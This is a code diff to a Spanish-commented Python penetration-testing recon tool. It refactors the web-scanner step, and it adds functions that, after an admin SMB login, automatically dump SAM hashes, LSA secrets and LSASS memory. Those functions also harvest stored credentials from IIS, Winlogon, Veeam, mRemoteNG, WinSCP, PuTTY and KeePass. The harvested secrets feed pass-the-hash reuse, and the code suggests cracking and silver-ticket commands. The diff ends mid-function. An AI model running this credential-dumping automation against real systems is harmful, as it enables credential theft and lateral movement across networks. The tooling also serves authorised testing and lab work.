@@ -162,7 +162,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.33.0"
+__version__ = "2.34.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -10308,75 +10308,63 @@ def _nikto_trace_xst(out):
     return bool(_NIKTO_TRACE_RE.search(out or ""))
 
 
-def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None, extra_urls=None):
-    """Escáneres web LENTOS y opt-in (--nikto/--nuclei/--cms-scan/--crawl): cada uno
-    puede tardar varios minutos. Se llaman aparte y DESPUÉS del informe HTML
-    preliminar (ver footprint_web_slow() en run_one) para no bloquearlo con algo que
-    puede ser la parte más lenta de todo el recon. Muta `res` (el footprint que ya
-    dejó fp_web_fast()) en su sitio — no crea uno nuevo ni devuelve nada.
-    `extra_urls`: directorios/rutas que ffuf ya descubrió (ver _seed_urls) — nuclei y katana los
-    reciben como objetivos ADEMÁS de la raíz (antes solo veían '/', y lo que vive en un directorio
-    no enlazado —el /cgi-bin/ de Shocker— quedaba fuera). nikto sigue en la raíz."""
-    scheme = web_scheme(p)
-    port = p["port"]
-    target = hostname or ip
-    url = f"{scheme}://{target}:{port}/"
-    _xu = [a for u in (extra_urls or []) for a in ("-u", u)]   # '-u' repetido: nuclei y katana aceptan varios
+def _fp_web_nikto(res, url, port):
+    if have("nikto"):
+        info(f"nikto contra {url} — puede tardar VARIOS MINUTOS (escaneo completo de vulnerabilidades/configuración conocidas)")
+        rc, out = run_capture(["nikto", "-h", url, "-ask", "no"], timeout=1200)
+        _step(res, f"nikto -h {url}", rc == 0, out,
+              note="escaneo completo de vulnerabilidades/configuración conocidas (--nikto: opt-in, lento — varios minutos)")
+        n_items = _parse_nikto_items(out)
+        if n_items:
+            res["findings"].append(("media", f"Nikto {port}: {n_items} ítem(s) reportados (detalle completo en los pasos de esta sección)"))
+        if _nikto_trace_xst(out):
+            _trace_f = (f"Nikto {port}: método HTTP TRACE activo — vulnerable a XST (Cross-Site Tracing): "
+                "una página con un script vulnerable a XSS en OTRO sitio puede usar TRACE para leer "
+                "cookies HttpOnly, saltándose esa protección")
+            res["findings"].append(("alta", _trace_f))
+            _trace_cmd = (
+                f"curl -X TRACE -v {url}   # confirma el método TRACE activo (nikto ya lo marcó arriba) — "
+                "deshabilítalo en la config del servidor (Apache: 'TraceEnable off')")
+            res["next"].append(_trace_cmd)
+            _attach_cmd(res, _trace_f, [_trace_cmd])
+    else:
+        res["missing"].append("nikto")
 
-    if NIKTO:
-        if have("nikto"):
-            info(f"nikto contra {url} — puede tardar VARIOS MINUTOS (escaneo completo de vulnerabilidades/configuración conocidas)")
-            rc, out = run_capture(["nikto", "-h", url, "-ask", "no"], timeout=1200)
-            _step(res, f"nikto -h {url}", rc == 0, out,
-                  note="escaneo completo de vulnerabilidades/configuración conocidas (--nikto: opt-in, lento — varios minutos)")
-            n_items = _parse_nikto_items(out)
-            if n_items:
-                res["findings"].append(("media", f"Nikto {port}: {n_items} ítem(s) reportados (detalle completo en los pasos de esta sección)"))
-            if _nikto_trace_xst(out):
-                _trace_f = (f"Nikto {port}: método HTTP TRACE activo — vulnerable a XST (Cross-Site Tracing): "
-                    "una página con un script vulnerable a XSS en OTRO sitio puede usar TRACE para leer "
-                    "cookies HttpOnly, saltándose esa protección")
-                res["findings"].append(("alta", _trace_f))
-                _trace_cmd = (
-                    f"curl -X TRACE -v {url}   # confirma el método TRACE activo (nikto ya lo marcó arriba) — "
-                    "deshabilítalo en la config del servidor (Apache: 'TraceEnable off')")
-                res["next"].append(_trace_cmd)
-                _attach_cmd(res, _trace_f, [_trace_cmd])
-        else:
-            res["missing"].append("nikto")
 
-    if NUCLEI:
-        if have("nuclei"):
-            info(f"nuclei contra {url} — plantillas de la comunidad, puede tardar varios minutos")
-            # -or (sin req/resp, salida compacta), -silent/-nc (solo hallazgos, sin color),
-            # severidad low+ (se descarta el ruido 'info' de detección de tecnología).
-            cmd = ["nuclei", "-u", url] + _xu + ["-jsonl", "-silent", "-nc", "-or",
-                   "-severity", "low,medium,high,critical", "-timeout", "10"]
-            # Si las plantillas ya están en disco, -duc salta el update-check de cada run
-            # (no toca la red — útil tras la VPN de HTB). Si NO están, se omite para que
-            # nuclei las autodescargue esta primera vez (necesita internet).
-            if _nuclei_templates_present():
-                cmd.append("-duc")
-            rc, out = run_capture(cmd, timeout=1800)
-            _step(res, shlex.join(cmd), rc == 0, out,
-                  note="nuclei: plantillas de la comunidad (CVEs, exposiciones, misconfig) — --nuclei: opt-in, lento/ruidoso")
-            hits = _nuclei_summary(out)
-            if hits:
-                worst = hits[0]["sev"]
-                res["findings"].append((worst,
-                    f"Nuclei {port}: {len(hits)} hallazgo(s) de plantilla (peor: {hits[0]['raw']}) — detalle en los pasos"))
-                for h in hits[:25]:
-                    res["findings"].append((h["sev"],
-                        f"Nuclei {port}: [{h['raw']}] {h['id']}{(' — ' + h['name']) if h['name'] else ''} ({h['at']})"))
-            elif _NUCLEI_NO_TPL_RE.search(out):
-                # nuclei corrió pero no tenía plantillas (típico de -duc en la 1ª vez, o un
-                # objetivo offline donde no pudo autodescargarlas). Avisamos con el fix.
-                warn("nuclei no tiene plantillas descargadas — corre 'nuclei -update-templates' "
-                     "una vez (con internet) y reintenta con --nuclei.")
-                res["next"].append("nuclei -update-templates   # descarga las plantillas de nuclei (una vez, necesita internet)")
-        else:
-            res["missing"].append("nuclei")
+def _fp_web_nuclei(res, url, port, xu):
+    if have("nuclei"):
+        info(f"nuclei contra {url} — plantillas de la comunidad, puede tardar varios minutos")
+        # -or (sin req/resp, salida compacta), -silent/-nc (solo hallazgos, sin color),
+        # severidad low+ (se descarta el ruido 'info' de detección de tecnología).
+        cmd = ["nuclei", "-u", url] + xu + ["-jsonl", "-silent", "-nc", "-or",
+               "-severity", "low,medium,high,critical", "-timeout", "10"]
+        # Si las plantillas ya están en disco, -duc salta el update-check de cada run
+        # (no toca la red — útil tras la VPN de HTB). Si NO están, se omite para que
+        # nuclei las autodescargue esta primera vez (necesita internet).
+        if _nuclei_templates_present():
+            cmd.append("-duc")
+        rc, out = run_capture(cmd, timeout=1800)
+        _step(res, shlex.join(cmd), rc == 0, out,
+              note="nuclei: plantillas de la comunidad (CVEs, exposiciones, misconfig) — --nuclei: opt-in, lento/ruidoso")
+        hits = _nuclei_summary(out)
+        if hits:
+            worst = hits[0]["sev"]
+            res["findings"].append((worst,
+                f"Nuclei {port}: {len(hits)} hallazgo(s) de plantilla (peor: {hits[0]['raw']}) — detalle en los pasos"))
+            for h in hits[:25]:
+                res["findings"].append((h["sev"],
+                    f"Nuclei {port}: [{h['raw']}] {h['id']}{(' — ' + h['name']) if h['name'] else ''} ({h['at']})"))
+        elif _NUCLEI_NO_TPL_RE.search(out):
+            # nuclei corrió pero no tenía plantillas (típico de -duc en la 1ª vez, o un
+            # objetivo offline donde no pudo autodescargarlas). Avisamos con el fix.
+            warn("nuclei no tiene plantillas descargadas — corre 'nuclei -update-templates' "
+                 "una vez (con internet) y reintenta con --nuclei.")
+            res["next"].append("nuclei -update-templates   # descarga las plantillas de nuclei (una vez, necesita internet)")
+    else:
+        res["missing"].append("nuclei")
 
+
+def _fp_web_cms(res, url, port, whatweb_out):
     cms = _detect_cms(whatweb_out)
     if CMS_SCAN and cms == "wordpress":
         if have("wpscan"):
@@ -10427,6 +10415,8 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None, extra_urls=N
         else:
             res["missing"].append("droopescan")
 
+
+def _fp_web_crawl(res, url, port, ip, target, hostname, _xu, whatweb_out):
     if CRAWL:
         if have("katana"):
             # --crawl ya va PROFUNDO sin flags de más: si hay un navegador real (Chrome/Chromium) en el
@@ -10711,6 +10701,29 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None, extra_urls=N
                                 " y decodifica con 'base64 -d'")
         else:
             res["missing"].append("katana")
+
+
+def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None, extra_urls=None):
+    """Escáneres web LENTOS y opt-in (--nikto/--nuclei/--cms-scan/--crawl): cada uno
+    puede tardar varios minutos. Se llaman aparte y DESPUÉS del informe HTML
+    preliminar (ver footprint_web_slow() en run_one) para no bloquearlo con algo que
+    puede ser la parte más lenta de todo el recon. Muta `res` (el footprint que ya
+    dejó fp_web_fast()) en su sitio — no crea uno nuevo ni devuelve nada.
+    `extra_urls`: directorios/rutas que ffuf ya descubrió (ver _seed_urls) — nuclei y katana los
+    reciben como objetivos ADEMÁS de la raíz (antes solo veían '/', y lo que vive en un directorio
+    no enlazado —el /cgi-bin/ de Shocker— quedaba fuera). nikto sigue en la raíz."""
+    scheme = web_scheme(p)
+    port = p["port"]
+    target = hostname or ip
+    url = f"{scheme}://{target}:{port}/"
+    _xu = [a for u in (extra_urls or []) for a in ("-u", u)]   # '-u' repetido: nuclei y katana aceptan varios
+
+    if NIKTO:
+        _fp_web_nikto(res, url, port)
+    if NUCLEI:
+        _fp_web_nuclei(res, url, port, _xu)
+    _fp_web_cms(res, url, port, whatweb_out)
+    _fp_web_crawl(res, url, port, ip, target, hostname, _xu, whatweb_out)
 
 
 def fp_elastic(ip, ports, services, host, deep):
@@ -14364,6 +14377,466 @@ def _parse_ioxidresolver(out):
     return addrs
 
 
+def _dump_sam(res, base_cmd, shown_base, ip, p, pool):
+    rc, out = run_capture(base_cmd + ["--sam"], timeout=90, quiet=True)
+    out = out or ""
+    accounts = _parse_nxc_sam(out)
+    safe_out = _mask_out(out, p)
+    _step(res, shown_base + " --sam", bool(accounts), safe_out,
+          note="Pwn3d! por SMB → volcado automático de SAM (hashes de cuentas locales) con la misma credencial de admin")
+    for acc in accounts:
+        builtin = acc["rid"] in _SAM_BUILTIN_DISABLED_RIDS
+        if acc["blank"]:
+            if builtin:
+                # Guest/DefaultAccount nacen con contraseña vacía Y deshabilitados: NO es un
+                # "login directo sin contraseña" como sonaba antes (dos falsos 'critica' por
+                # host en cualquier Windows reciente) — se deja como dato, no como alarma.
+                res["findings"].append(("info",
+                    f"SAM: «{acc['user']}» (RID {acc['rid']}) con contraseña vacía — cuenta integrada, "
+                    "normalmente DESHABILITADA (sin impacto salvo que alguien la haya activado)"))
+            else:
+                _sam_blank = (f"SAM: «{acc['user']}» (RID {acc['rid']}) tiene la contraseña VACÍA (hash NTLM nulo) — login directo sin contraseña")
+                res["findings"].append(("critica", _sam_blank))
+                _attach_cmd(res, _sam_blank, [_loot_reuse_cmd(acc["user"], "", ip, note="contraseña vacía en SAM")])
+        else:
+            _sam_h = (f"SAM: hash NTLM de «{acc['user']}» (RID {acc['rid']}): {acc['nt_hash']}"
+                + (" — cuenta integrada normalmente deshabilitada; crackeo offline / PtH solo si está activa"
+                   if builtin else " — pass-the-hash o crackeo offline"))
+            res["findings"].append(("alta", _sam_h))
+            if not builtin:
+                _attach_cmd(res, _sam_h, [_loot_reuse_cmd(acc["user"], acc["nt_hash"], ip, is_hash=True, note="hash NTLM del SAM")])
+    # #28: cuentas locales que COMPARTEN el mismo hash NT = MISMA contraseña (reuso) — crackear o
+    # hacer PtH de una vale para todas; y suele significar que esa contraseña es la de un admin
+    # desplegada por imagen/GPO. Se detecta sobre el SAM ya volcado (dato que ya teníamos).
+    _nt_groups = {}
+    for acc in accounts:
+        if not acc["blank"]:
+            _nt_groups.setdefault(acc["nt_hash"].lower(), []).append(acc["user"])
+    for _nt, _accs in _nt_groups.items():
+        if len(_accs) >= 2:
+            _shared = (f"SAM: {len(_accs)} cuentas locales comparten el MISMO hash NT "
+                       f"(misma contraseña, reuso) — {', '.join(sorted(_accs))}: crackear/PtH una vale para todas")
+            res["findings"].append(("alta", _shared))
+            _attach_cmd(res, _shared, [_loot_reuse_cmd(sorted(_accs)[0], _nt, ip, is_hash=True, note="hash NT compartido (misma clave en varias cuentas)")])
+    if pool is not None:   # retroalimentación: cada hash NTLM de SAM vale para pass-the-hash en otros servicios
+        for acc in accounts:
+            # NO se reprueba automáticamente: la cuenta de máquina ('$'); el hash de la
+            # contraseña VACÍA (PtH de una cuenta sin contraseña no aporta nada, solo ruido);
+            # ni las cuentas integradas deshabilitadas por defecto (Guest/DefaultAccount/
+            # WDAGUtilityAccount) — su hash SIGUE en el informe para uso manual, pero
+            # espamearlo por winrm/wmi/smb/rdp solo genera intentos inútiles (visto en vivo:
+            # un volcado de MS01 metía DefaultAccount y WDAGUtilityAccount en la cadena de
+            # reutilización contra los 4 servicios, sin que ninguna pudiera autenticar).
+            if (acc["user"] and not acc["user"].endswith("$")
+                    and not acc["blank"] and acc["rid"] not in _SAM_BUILTIN_DISABLED_RIDS):
+                _pool_add(pool, acc["user"], acc["nt_hash"], True)
+
+
+def _dump_lsa(res, base_cmd, shown_base, ip, p, pool):
+    rc2, out2 = run_capture(base_cmd + ["--lsa"], timeout=90, quiet=True)
+    out2 = out2 or ""
+    lsa = _parse_nxc_lsa(out2)
+    lsa_hit = bool(lsa["dpapi"] or lsa["nlkm"] or lsa["mscache"] or lsa["machine"]
+                   or lsa["creds"] or lsa["raw"])
+    safe_out2 = _mask_out(out2, p)
+    _step(res, shown_base + " --lsa", lsa_hit, safe_out2,
+          note="Pwn3d! por SMB → volcado automático de LSA secrets (DPAPI/NL$KM/MSCache/credenciales de servicio) con la misma credencial de admin")
+    # Credenciales EN TEXTO CLARO: el premio. Al pool con el usuario SIN el prefijo
+    # 'DOMINIO\\' (nxc infiere el dominio del objetivo; con el prefijo literal el login
+    # falla aunque la credencial sea válida); en el informe se muestra la forma completa.
+    for user, secret in lsa["creds"]:
+        _lsa_ct = (f"LSA: credencial en texto claro encontrada — «{user}:{secret}»   # probarla en otros servicios (--creds-file)")
+        res["findings"].append(("critica", _lsa_ct))
+        _attach_cmd(res, _lsa_ct, [_loot_reuse_cmd(user, secret, ip, note="credencial en claro de LSA secrets")])
+    if pool is not None:
+        for user, secret in lsa["creds"]:
+            bare = re.split(r"[\\/]", user)[-1]   # 'INLANEFREIGHT\\tpetty' → 'tpetty'
+            _pool_add(pool, bare, secret, False)
+    # MSCache v2 / DCC2: crackeable offline, NO al pool (no es PtH ni contraseña).
+    for user, _dcc in lsa["mscache"]:
+        _dcc_bare = re.split(r"[\\/]", user)[-1]
+        _dcc_f = (f"LSA/MSCache: hash DCC2 de «{user}» — crackeable offline con hashcat -m 2100 (no sirve para pass-the-hash)")
+        res["findings"].append(("alta", _dcc_f))
+        _attach_cmd(res, _dcc_f, [
+            f"hashcat -m 2100 <hash_DCC2_de_{_dcc_bare}> /usr/share/wordlists/rockyou.txt"
+            "   # DCC2: crackeo offline (nxc guardó los hashes en ~/.nxc/logs/); NO sirve para pass-the-hash"])
+    if lsa["mscache"]:
+        res["next"].append(
+            "hashcat -m 2100 <hashes_DCC2> /usr/share/wordlists/rockyou.txt   "
+            "# MSCache v2 volcado arriba: crackéalo offline (nxc ya los guardó en ~/.nxc/logs/)")
+    # Cuenta de máquina: secretos del propio equipo (silver ticket / PtH de máquina).
+    if lsa["machine"]:
+        _mach_f = (f"LSA: {len(lsa['machine'])} secreto(s) de la cuenta de máquina volcado(s) (claves Kerberos / "
+            "plain_password_hex / NTLM) — silver ticket o PtH de la cuenta de equipo (ver salida cruda del paso)")
+        res["findings"].append(("alta", _mach_f))
+        _attach_cmd(res, _mach_f, [
+            f"impacket-ticketer -nthash <NTLM_maquina_del_volcado> -domain-sid <SID_dominio> -domain <DOMINIO> "
+            f"-spn cifs/{ip} Administrator   # silver ticket con la clave de la cuenta de máquina (plain_password_hex/NTLM de la salida cruda)"])
+    if lsa["dpapi"]:
+        _dpapi_f = (f"LSA: {len(lsa['dpapi'])} clave(s) DPAPI volcada(s) (máquina/usuario) — ver salida cruda del paso")
+        res["findings"].append(("alta", _dpapi_f))
+        _attach_cmd(res, _dpapi_f, [
+            f"nxc smb {ip} -u USER -p PASS --dpapi   # descifra secretos DPAPI (credenciales de navegador/RDP/Wi-Fi) con la masterkey volcada"])
+    if lsa["nlkm"]:
+        _nlkm_f = "LSA: NL$KM volcada (clave de credenciales de dominio cacheadas)"
+        res["findings"].append(("alta", _nlkm_f))
+        _attach_cmd(res, _nlkm_f, [
+            "hashcat -m 2100 <hashes_DCC2> /usr/share/wordlists/rockyou.txt"
+            "   # NL$KM descifra los DCC2 cacheados (ya volcados por --lsa); crackéalos offline"])
+
+
+def _dump_lsassy(res, base_cmd, shown_base, ip, p, pool):
+    # lsassy: volcado de MEMORIA de lsass.exe (método por defecto 'comsvcs' = comsvcs.dll
+    # MiniDump). A diferencia de --sam (solo cuentas LOCALES) y --lsa (secretos EN REPOSO:
+    # servicios/DPAPI/NL$KM), esto saca la credencial de CUALQUIER sesión con token activo
+    # en la máquina AHORA MISMO, local o de dominio — si un Domain Admin se conectó por
+    # RDP/consola/servicio y su sesión sigue viva, su hash/contraseña sale aquí. Mucho más
+    # ruidoso que --sam/--lsa (acceso a lsass.exe es de los IOC más vigilados por Defender
+    # ATP/Sysmon Event 10) y puede fallar limpio con Credential Guard o LSA en modo
+    # protegido (RunAsPPL) aunque la cuenta SÍ sea admin real — nxc ya lo encaja como "sin
+    # botín" en ese caso, igual que cualquier otro módulo sin hallazgo.
+    rc3, out3 = run_capture(base_cmd + ["-M", "lsassy"], timeout=180, quiet=True)
+    out3 = out3 or ""
+    lsassy_creds, lsassy_tickets = _parse_lsassy(out3)
+    safe_out3 = _mask_out(out3, p)
+    _step(res, shown_base + " -M lsassy", bool(lsassy_creds), safe_out3,
+          note="Pwn3d! por SMB → volcado de MEMORIA de lsass.exe (lsassy): credenciales de cualquier "
+               "sesión activa en la máquina — MÁS RUIDOSO que --sam/--lsa (IOC vigilado por EDR/Defender); "
+               "puede fallar limpio con Credential Guard / LSA en modo protegido (RunAsPPL)")
+    for user, secret, cred_is_hash in lsassy_creds:
+        if cred_is_hash:
+            _ls_f = (f"LSASS: hash de sesión activa — «{user}»: {secret}   # pass-the-hash o crackeo offline")
+            res["findings"].append(("critica", _ls_f))
+            _attach_cmd(res, _ls_f, [_loot_reuse_cmd(user, secret, ip, is_hash=True, note="hash de sesión activa (LSASS)")])
+        else:
+            _ls_f = (f"LSASS: credencial en TEXTO CLARO de sesión activa — «{user}:{secret}»   # probarla en otros servicios (--creds-file)")
+            res["findings"].append(("critica", _ls_f))
+            _attach_cmd(res, _ls_f, [_loot_reuse_cmd(user, secret, ip, note="credencial en claro de sesión activa (LSASS)")])
+    if pool is not None:
+        for user, secret, cred_is_hash in lsassy_creds:
+            bare = re.split(r"[\\/]", user)[-1]   # 'INLANEFREIGHT\\dadmin' → 'dadmin'
+            if bare and not bare.endswith("$"):
+                _pool_add(pool, bare, secret, cred_is_hash)
+    if "[OPSEC]" in out3:
+        res["findings"].append(("media",
+            "LSASS: lsassy no pudo borrar su fichero de volcado en el objetivo al terminar — "
+            "queda un artefacto de credential dumping en disco (ver salida cruda del paso)"))
+    if lsassy_tickets:
+        n_tk, tk_path = lsassy_tickets
+        res["next"].append(
+            f"ls -la {tk_path}   # lsassy volcó {n_tk} ticket(s) Kerberos de la sesión activa en {ip} "
+            "(guardados en TU máquina, no en el objetivo)")
+
+
+def _dump_iis(res, base_cmd, shown_base, ip, p, pool):
+    # iis: credenciales EN CLARO de los Application Pools de IIS (appcmd.exe list apppool
+    # /@t:*) — un fallo de higiene clásico (cuentas de servicio con contraseña en el XML de
+    # configuración de IIS). Formato confirmado contra el código fuente real del módulo
+    # (nxc/modules/iis.py): si no hay IIS/appcmd.exe, falla limpio ("not applicable"), igual
+    # de barato que --lsa/-M lsassy cuando no hay nada que sacar — se lanza siempre tras un
+    # Pwn3d!, sin precondición propia que comprobar antes (operator-asked: "he visto uno de
+    # iis también").
+    rc4, out4 = run_capture(base_cmd + ["-M", "iis"], timeout=60, quiet=True)
+    out4 = out4 or ""
+    iis_creds = _parse_iis_appcmd(out4)
+    safe_out4 = _mask_out(out4, p)
+    _step(res, shown_base + " -M iis", bool(iis_creds), safe_out4,
+          note="Pwn3d! por SMB → credenciales en claro de los Application Pools de IIS (appcmd.exe), "
+               "si el equipo tiene IIS instalado")
+    for user, secret in iis_creds:
+        if secret:
+            _iis_f = (f"IIS: credencial en TEXTO CLARO de un Application Pool — «{user}:{secret}»   "
+                "# probarla en otros servicios (--creds-file)")
+            res["findings"].append(("critica", _iis_f))
+            _attach_cmd(res, _iis_f, [_loot_reuse_cmd(user, secret, ip, note="credencial del Application Pool de IIS")])
+        else:
+            res["findings"].append(("media",
+                f"IIS: Application Pool corre como «{user}» SIN contraseña (cuenta integrada o mal configurada)"))
+    if pool is not None:
+        for user, secret in iis_creds:
+            if secret:
+                bare = re.split(r"[\\/]", user)[-1]
+                _pool_add(pool, bare, secret, False)
+
+
+def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
+    # ── Lote 1 (OSCP-safe, SOLO LECTURA): "cofres de credenciales" tras Pwn3d! ──────
+    # Batched en UNA sola llamada nxc ('-M a -M b -M c …') — comparte conexión SMB y
+    # reduce el runtime a los 15 módulos en una ~sola cadena en vez de 15 llamadas.
+    # Cada módulo del lote hace SOLO LECTURA (registro, SYSVOL, DB de apps). Si falta
+    # el programa en el objetivo, nxc falla limpio por módulo; los demás siguen.
+    _loot_mods = ("gpp_autologin", "reg-winlogon", "eventlog_creds", "powershell_history",
+                  "veeam", "mremoteng", "rdcman", "winscp", "putty", "keepass_discover")
+    rc5, out5 = run_capture(base_cmd + [a for m in _loot_mods for a in ("-M", m)],
+                            timeout=240, quiet=True)
+    out5 = out5 or ""
+    safe_out5 = _mask_out(out5, p)
+    per5 = _nxc_split_by_module(out5, _loot_mods)
+    _loot_hit = False
+    _loot_shown = shown_base + " " + " ".join(f"-M {m}" for m in _loot_mods)
+    _step(res, _loot_shown, False, safe_out5,   # 'False' provisional, se actualiza abajo
+          note="Pwn3d! por SMB → batched: cofres de credenciales en SYSVOL/registro/aplicaciones "
+               "(GPP autologon, Winlogon, event log, PowerShell history, Veeam, mRemoteNG, RDCMan, "
+               "WinSCP, PuTTY, KeePass) — SOLO LECTURA por módulo; si falta en el objetivo, falla limpio")
+    # gpp_autologin
+    gpp_a = _parse_gpp_autologin(per5["gpp_autologin"])
+    if gpp_a["usernames"] and gpp_a["passwords"]:
+        _loot_hit = True
+        for user, pw in zip(gpp_a["usernames"], gpp_a["passwords"], strict=False):
+            res["findings"].append(("critica",
+                f"GPP autologon: credencial en TEXTO CLARO vía SYSVOL/Registry.xml — «{user}:{pw}»"))
+            if pool is not None:
+                _pool_add(pool, user, pw, False)
+    # reg-winlogon
+    reg_w = _parse_reg_winlogon(per5["reg-winlogon"])
+    reg_u = reg_w.get("DefaultUserName") or ""
+    reg_p = reg_w.get("DefaultPassword") or ""
+    if reg_u and reg_p:
+        _loot_hit = True
+        _winl_f = (f"Winlogon: autologon configurado en el registro — «{reg_u}:{reg_p}» (DefaultUserName/DefaultPassword)")
+        res["findings"].append(("critica", _winl_f))
+        _attach_cmd(res, _winl_f, [_loot_reuse_cmd(reg_u, reg_p, ip, note="autologon de Winlogon")])
+        if pool is not None:
+            _pool_add(pool, reg_u, reg_p, False)
+    # eventlog_creds
+    ev_creds = _parse_eventlog_creds(per5["eventlog_creds"])
+    for user, pw in ev_creds:
+        _loot_hit = True
+        _ev_f = (f"EventLog: credencial filtrada en Event ID 4688/Sysmon — «{user}:{pw}» "
+            "(línea de comandos con -u/-p; comprobar también en logs locales)")
+        res["findings"].append(("critica", _ev_f))
+        _attach_cmd(res, _ev_f, [_loot_reuse_cmd(user, pw, ip, note="credencial filtrada en EventLog")])
+        if pool is not None:
+            _pool_add(pool, user, pw, False)
+    # powershell_history
+    ps_files = _parse_powershell_history(per5["powershell_history"])
+    if ps_files:
+        _loot_hit = True
+        for path, kws in ps_files:
+            _psh_f = (f"PowerShell history ({path}): palabras sensibles [{', '.join(kws)}] — "
+                "revisa la salida cruda del paso para ver las líneas completas")
+            res["findings"].append(("alta", _psh_f))
+            _attach_cmd(res, _psh_f, [
+                "grep -iE 'password|passwd| -p |convertto-securestring|net user|ssh |token|apikey|-AsPlainText' "
+                f"{path}   # las líneas con credenciales ya están en la salida capturada: léelas (ConsoleHost_history.txt)"])
+    # veeam
+    vcreds = _parse_veeam(per5["veeam"])
+    for user, pw, desc in vcreds:
+        _loot_hit = True
+        _vm_f = (f"Veeam: credencial en DB SQL de Veeam — «{user}:{pw}» ({desc})")
+        res["findings"].append(("critica", _vm_f))
+        _attach_cmd(res, _vm_f, [_loot_reuse_cmd(user, pw, ip, note="credencial de Veeam (suele ser cuenta de servicio/backup con privilegios)")])
+        if pool is not None:
+            _pool_add(pool, user, pw, False)
+    # mremoteng
+    mcreds = _parse_mremoteng(per5["mremoteng"])
+    for user, pw, host_ in mcreds:
+        _loot_hit = True
+        _mr_f = (f"mRemoteNG: credencial en confCons.xml — «{user}:{pw}»"
+            + (f" (host {host_})" if host_ else ""))
+        res["findings"].append(("critica", _mr_f))
+        _attach_cmd(res, _mr_f, [_loot_reuse_cmd(user, pw, host_ or ip, note="credencial guardada en mRemoteNG")])
+        if pool is not None:
+            _pool_add(pool, user, pw, False)
+    # rdcman
+    rcreds = _parse_rdcman(per5["rdcman"])
+    for user, pw, server in rcreds:
+        _loot_hit = True
+        _rd_f = (f"RDCMan: credencial en RDCMan.settings — «{user}:{pw}»"
+            + (f" (server {server})" if server else ""))
+        res["findings"].append(("critica", _rd_f))
+        _attach_cmd(res, _rd_f, [_loot_reuse_cmd(user, pw, server or ip, note="credencial guardada en RDCMan")])
+        if pool is not None:
+            _pool_add(pool, user, pw, False)
+    # winscp
+    wcreds = _parse_winscp(per5["winscp"])
+    for sess, host_, user, pw in wcreds:
+        _loot_hit = True
+        _ws_f = (f"WinSCP: credencial en sesión '{sess}' — «{user}:{pw}»"
+            + (f" (host {host_})" if host_ else ""))
+        res["findings"].append(("critica", _ws_f))
+        _attach_cmd(res, _ws_f, [_loot_reuse_cmd(user, pw, host_ or ip, note=f"credencial WinSCP de la sesión '{sess}'")])
+        if pool is not None and user and pw:
+            _pool_add(pool, user, pw, False)
+    # putty
+    psess = _parse_putty_sessions(per5["putty"])
+    if psess:
+        _loot_hit = True
+        _pu_name, _pu_host = psess[0][0], psess[0][1]
+        _pu_f = (f"PuTTY: {len(psess)} sesión(es) con clave privada SSH descargada(s) a tu máquina — "
+            + ", ".join(f"{n}@{h}" for n, h, _ in psess[:5])
+            + (" …" if len(psess) > 5 else "")
+            + " (probar con 'ssh -i <ruta-local>' contra el host de cada sesión)")
+        res["findings"].append(("alta", _pu_f))
+        _attach_cmd(res, _pu_f, [
+            f"ssh -i <ruta-local-clave-{_pu_name}> {_pu_name}@{_pu_host or '<host-de-la-sesión>'}"
+            "   # clave privada PuTTY ya descargada: úsala contra el host de esa sesión (chmod 600 primero)"])
+    # keepass_discover: proceso encontrado = precondición de keepass_trigger (paso MANUAL)
+    kp = _parse_keepass_discover(per5["keepass_discover"])
+    kp_running = bool(kp["processes"])
+    if kp["files"]:
+        _loot_hit = True
+        _kpf0 = next((f for f in kp["files"] if f.lower().endswith(".kdbx")), kp["files"][0])
+        _kp_files_f = (f"KeePass: {len(kp['files'])} fichero(s) encontrado(s) (KDBX/config) — "
+            + ", ".join(kp["files"][:3]) + (" …" if len(kp["files"]) > 3 else ""))
+        res["findings"].append(("alta", _kp_files_f))
+        _attach_cmd(res, _kp_files_f, [
+            f"keepass2john {_kpf0} > kp.hash && hashcat -m 13400 kp.hash /usr/share/wordlists/rockyou.txt"
+            "   # descarga el .kdbx y crackea la clave maestra offline (si no hay keyfile/Windows-account)"])
+    if kp_running:
+        _loot_hit = True
+        proc_users = sorted({pu for _, _, pu in kp["processes"]})
+        _kp_txt = (f"KeePass EN EJECUCIÓN sobre el objetivo (usuario(s): {', '.join(proc_users)}) — "
+                   "precondición de '-M keepass_trigger': configura un disparador MALICIOSO en "
+                   "KeePass para que exporte la base en texto claro la próxima vez que el usuario "
+                   "haga login (ACTIVO: ESCRIBE la configuración de KeePass en el objetivo) — "
+                   "palantir no lo encadena solo")
+        res["findings"].append(("critica", _kp_txt))
+        _attach_cmd(res, _kp_txt, [
+            shown_base + " -M keepass_trigger -o KEEPASS_PATH=<ruta_KeePass.config.xml>   "
+            "# paso MANUAL (ACTIVO, muta config). Por defecto exporta a C:\\Users\\Public\\export.xml; "
+            "revisa 'nxc smb <ip> -u U -p P -M keepass_trigger -o ACTION=CLEAN' para deshacer"])
+    # Resumen del paso (actualiza el _step de arriba sin volverlo a añadir)
+    res["steps"][-1]["ok"] = _loot_hit
+
+
+def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
+    # ── Lote 2 (OSCP-safe, SOLO LECTURA): detección/estado del equipo ──────────────
+    # Chequeos one-shot (una línea de estado por módulo) que informan de postura de
+    # seguridad y precondiciones para pasos MANUALES. Batched igual que el lote 1.
+    _det_mods = ("runasppl", "bitlocker", "uac", "install_elevated", "ntlmv1", "spooler",
+                 "printnightmare", "remove-mic", "enum_cve", "enum_av", "msol")
+    rc6, out6 = run_capture(base_cmd + [a for m in _det_mods for a in ("-M", m)],
+                            timeout=240, quiet=True)
+    out6 = out6 or ""
+    safe_out6 = _mask_out(out6, p)
+    per6 = _nxc_split_by_module(out6, _det_mods)
+    _det_hit = False
+    _det_shown = shown_base + " " + " ".join(f"-M {m}" for m in _det_mods)
+    _step(res, _det_shown, False, safe_out6,
+          note="Pwn3d! por SMB → batched: detección de postura (RunAsPPL/BitLocker/UAC/"
